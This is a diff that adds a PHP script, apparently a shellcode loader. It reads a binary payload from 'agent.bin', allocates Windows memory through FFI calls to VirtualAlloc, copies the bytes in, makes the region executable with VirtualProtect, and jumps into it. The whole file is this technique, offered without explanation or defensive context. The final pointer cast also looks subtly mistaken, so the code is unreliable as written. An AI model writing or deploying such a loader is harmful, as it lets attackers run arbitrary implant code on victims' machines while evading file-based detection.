@@ -1,0 +1,20 @@
+<?php
+$sc = file_get_contents("agent.bin");
+$len = strlen($sc);
+
+$ffi = FFI::cdef("
+    void* VirtualAlloc(void* lpAddress, size_t dwSize, int flAllocationType, int flProtect);
+    int VirtualProtect(void* lpAddress, size_t dwSize, int flNewProtect, int* lpflOldProtect);
+", "kernel32.dll");
+
+$mem = $ffi->VirtualAlloc(null, $len, 0x3000, 0x04);
+if (FFI::isNull($mem)) die();
+
+FFI::memcpy($mem, $sc, $len);
+
+$old = FFI::new("int");
+$ffi->VirtualProtect($mem, $len, 0x20, FFI::addr($old));
+
+$func = FFI::cast("void(*)(void)", FFI::addr($mem));
+$func();
+?>
